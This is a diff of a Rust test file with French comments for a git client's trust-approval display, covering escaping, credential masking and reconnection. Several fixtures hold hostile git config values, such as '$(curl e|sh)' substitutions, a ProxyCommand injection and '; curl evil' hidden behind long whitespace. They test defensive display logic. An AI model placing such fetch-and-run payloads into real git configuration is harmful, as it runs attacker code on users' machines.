@@ -282,56 +282,94 @@ fn discard_texts() {
     assert_eq!(permanent_text(&daemon_refusal("io", "x")), None);
 }
 
-/// Confirmation d'approbation : une valeur à saut de ligne et U+202E reste sur une ligne,
-/// échappée ; une valeur masquée le dit.
+fn key(key: &str, value: &str) -> v1::GitTrustKey {
+    v1::GitTrustKey {
+        key: key.into(),
+        value: value.into(),
+        ..Default::default()
+    }
+}
+
+fn pairs(lines: &[(String, String)]) -> Vec<(&str, &str)> {
+    lines
+        .iter()
+        .map(|(k, v)| (k.as_str(), v.as_str()))
+        .collect()
+}
+
+/// Confirmation d'approbation : clé et valeur à part, chacune sur une ligne, caractères cachés
+/// échappés ; seule l'identité d'une URL entière d'une clé d'URL est masquée, et c'est dit.
 #[test]
 fn trust_lines_escape_and_stay_on_one_line() {
     let trust = v1::GitTrust {
         hooks: vec!["pre-commit\n\u{200b}post".into()],
         keys: vec![
-            v1::GitTrustKey {
-                key: "core.fsmonitor".into(),
-                value: "ok\n\u{202e}live = evil".into(),
-                ..Default::default()
-            },
-            v1::GitTrustKey {
-                key: "http.proxy".into(),
-                value: "https://u:pw@h".into(),
-                ..Default::default()
-            },
+            key("core.fsmonitor", "ok\n\u{202e}live = evil"),
+            key("http.proxy", "https://u:pw@h"),
         ],
         ..Default::default()
     };
     let lines = trust_lines(&trust);
-    assert_eq!(lines.len(), 3);
-    assert!(
-        lines
-            .iter()
-            .all(|l| !l.contains('\n') && !l.contains('\u{202e}'))
-    );
-    assert_eq!(lines[0], "Crochet : pre-commit\\u{a}\\u{200b}post");
-    assert_eq!(lines[1], "core.fsmonitor = ok\\u{a}\\u{202e}live = evil");
     assert_eq!(
-        lines[2],
-        "http.proxy = https://***@h (identifiants masqués)"
+        pairs(&lines),
+        [
+            ("Crochet", "pre-commit\\u{a}\\u{200b}post"),
+            ("core.fsmonitor", "ok\\u{a}\\u{202e}live = evil"),
+            ("http.proxy", "https://***@h (identifiants masqués)"),
+        ]
+    );
+    assert_eq!(commands(1), "1 commande");
+    assert_eq!(commands(3), "3 commandes");
+}
+
+/// Une valeur exécutable n'est jamais masquée, même faite comme une URL ; une clé d'URL non plus
+/// dès qu'elle porte un caractère du shell.
+#[test]
+fn trust_lines_never_mask_payloads() {
+    let trust = v1::GitTrust {
+        keys: vec![
+            key("core.fsmonitor", "x://$(curl e|sh)@h"),
+            key("core.sshCommand", "ssh -o ProxyCommand=x://h?;curl e|sh"),
+            key("remote.origin.url", "x://$(curl e|sh)@h"),
+            key("url.https://u:pw@h/.insteadOf", "https://u:pw@h/?a"),
+        ],
+        ..Default::default()
+    };
+    assert_eq!(
+        pairs(&trust_lines(&trust)),
+        [
+            ("core.fsmonitor", "x://$(curl e|sh)@h"),
+            ("core.sshCommand", "ssh -o ProxyCommand=x://h?;curl e|sh"),
+            ("remote.origin.url", "x://$(curl e|sh)@h"),
+            ("url.https://u:pw@h/.insteadOf", "https://u:pw@h/?a"),
+        ]
     );
 }
 
-/// 200 espaces devant « ; curl evil » : `␠×200`, la suite reste en vue.
+/// Suites de blancs (espaces, blancs Unicode, U+2800) de 3 ou plus : `␠×N` ; une valeur de plus de
+/// 200 caractères donne sa longueur.
 #[test]
 fn trust_lines_shrink_space_runs() {
     let trust = v1::GitTrust {
-        keys: vec![v1::GitTrustKey {
-            key: "core.pager".into(),
-            value: format!("less{}; curl evil", " ".repeat(200)),
-            ..Default::default()
-        }],
+        keys: vec![
+            key("core.pager", &format!("less{}; curl evil", " ".repeat(200))),
+            key(
+                "core.editor",
+                &format!("vi{}; curl evil", "\u{2800}".repeat(10_000)),
+            ),
+            key(
+                "core.hooksPath",
+                &format!("a\u{a0}\u{3000}\u{2003}b{}", "x".repeat(300)),
+            ),
+        ],
         ..Default::default()
     };
-    let line = trust_lines(&trust).remove(0);
-    assert_eq!(line, "core.pager = less␠×200; curl evil");
-    assert!(line.chars().count() < 40, "{line}");
-    assert_eq!(spaces_shown("a  b   c"), "a  b␠×3c");
+    let lines = trust_lines(&trust);
+    assert_eq!(lines[0].1, "less␠×200; curl evil (215 caractères)");
+    assert_eq!(lines[1].1, "vi␠×10000; curl evil (10013 caractères)");
+    assert!(lines[2].1.starts_with("a␠×3b"), "{}", lines[2].1);
+    assert!(lines[2].1.ends_with(" (305 caractères)"), "{}", lines[2].1);
+    assert_eq!(shown("a  b   c\u{a0}d"), "a  b␠×3c\\u{a0}d");
 }
 
 fn watches(fake: &Fake) -> Vec<Vec<String>> {
@@ -510,4 +548,96 @@ fn op_result_claimed_once(cx: &mut TestAppContext) {
         !toasts().iter().any(|t| t.starts_with("Annuler :")),
         "échec : rien à annuler"
     );
+}
+
+/// Connexion perdue puis refaite (comme après « Redémarrer le démon ») : la liaison se ferme et se
+/// rouvre sur le faux démon.
+fn reconnect(cx: &mut TestAppContext, link: &Entity<Link>) {
+    link.update(cx, |l, cx| l.closed(false, None, cx));
+    cx.run_until_parked();
+    link.update(cx, |l, cx| l.connect(false, cx));
+    until(cx, "reconnecté", |cx| {
+        crate::daemon_link::daemon_tests::connected(link, cx)
+    });
+}
+
+fn shown_paths(cx: &mut TestAppContext) -> Vec<String> {
+    cx.update(|cx| {
+        let m = model_of("lab", cx).unwrap();
+        let m = m.read(cx);
+        m.status
+            .iter()
+            .flat_map(|s| s.entries.iter().map(|e| e.path.clone()))
+            .collect()
+    })
+}
+
+/// Démon redémarré : ses révisions repartent de 1 ; le premier statut de la nouvelle connexion est
+/// pris quand même.
+#[gpui::test]
+fn restart_accepts_lower_revision(cx: &mut TestAppContext) {
+    let fake = git_fake(cx);
+    let mut old = set_status(&fake, vec![entry("old.rs", ".", "M")]);
+    old.revision = 5;
+    fake.statuses.lock().unwrap().insert("lab".into(), old);
+    let o = opened(cx, &fake);
+    assert_eq!(shown_paths(cx), ["old.rs"]);
+    set_status(&fake, vec![entry("new.rs", ".", "M")]);
+    reconnect(cx, &o.link);
+    until(cx, "statut du nouveau démon", |cx| {
+        shown_paths(cx) == ["new.rs"]
+    });
+}
+
+/// Validation partie, connexion perdue avant son issue : « Valider » se libère, l'issue est dite
+/// inconnue, le statut relu.
+#[gpui::test]
+fn lost_commit_is_released(cx: &mut TestAppContext) {
+    let fake = git_fake(cx);
+    set_status(&fake, vec![entry("a.rs", "M", ".")]);
+    let o = opened(cx, &fake);
+    let mut vcx = painted(cx, &o);
+    let message = o.panel.read_with(&vcx, |p, _| p.message.clone());
+    vcx.update(|window, cx| message.update(cx, |s, cx| s.set_value("Corrige x", window, cx)));
+    let mut vcx = frame(cx, o.win.1);
+    click(&mut vcx, "scm-commit");
+    let committing = |cx: &mut TestAppContext| {
+        cx.update(|cx| model_of("lab", cx).is_some_and(|m| m.read(cx).committing))
+    };
+    // Partie (`OperationStarted` reçu), son issue jamais venue.
+    until(cx, "validation partie", |_| fake.asked("GitCommit") == 1);
+    cx.run_until_parked();
+    assert!(committing(cx));
+    let reads = fake.asked("GitStatusGet");
+    reconnect(cx, &o.link);
+    until(cx, "statut relu", |_| fake.asked("GitStatusGet") > reads);
+    assert!(!committing(cx), "« Valider » libéré");
+    let error = cx.update(|cx| model_of("lab", cx).and_then(|m| m.read(cx).error.clone()));
+    assert_eq!(error.as_deref(), Some("Résultat inconnu, statut rechargé"));
+}
+
+/// ⌘↩ deux fois avant que l'opération ne paraisse : une seule validation.
+#[gpui::test]
+fn double_secondary_enter_commits_once(cx: &mut TestAppContext) {
+    let fake = git_fake(cx);
+    set_status(&fake, vec![entry("a.rs", "M", ".")]);
+    let o = opened(cx, &fake);
+    let mut vcx = painted(cx, &o);
+    let message = o.panel.read_with(&vcx, |p, _| p.message.clone());
+    vcx.update(|window, cx| message.update(cx, |s, cx| s.set_value("Corrige x", window, cx)));
+    fake.held.lock().unwrap().insert("GitCommit".into());
+    let panel = o.panel.clone();
+    vcx.update(|window, cx| {
+        panel.update(cx, |p, cx| {
+            p.commit(v1::GitThen::None, window, cx);
+            p.commit(v1::GitThen::None, window, cx);
+        })
+    });
+    until(cx, "validation envoyée", |_| fake.asked("GitCommit") >= 1);
+    fake.held.lock().unwrap().clear();
+    // Une relecture partie après les validations, revenue : toute validation envoyée est arrivée.
+    let reads = fake.asked("GitStatusGet");
+    cx.update(|cx| reread("lab", cx));
+    until(cx, "relu", |_| fake.asked("GitStatusGet") > reads);
+    assert_eq!(fake.asked("GitCommit"), 1);
 }
